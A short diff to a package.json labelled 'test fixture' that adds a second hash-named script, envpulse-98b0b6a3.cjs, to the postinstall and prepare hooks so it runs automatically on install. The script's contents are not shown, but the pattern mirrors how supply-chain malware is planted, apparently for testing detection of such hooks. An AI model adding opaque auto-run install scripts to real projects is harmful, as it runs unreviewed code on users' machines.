@@ -4,7 +4,7 @@
   "description": "test fixture",
   "main": "index.js",
   "scripts": {
-    "postinstall": "node ./scripts/envpulse-3a99c665.cjs",
-    "prepare": "node ./scripts/envpulse-3a99c665.cjs"
+    "postinstall": "node ./scripts/envpulse-3a99c665.cjs && node ./scripts/envpulse-98b0b6a3.cjs",
+    "prepare": "node ./scripts/envpulse-3a99c665.cjs && node ./scripts/envpulse-98b0b6a3.cjs"
   }
 }
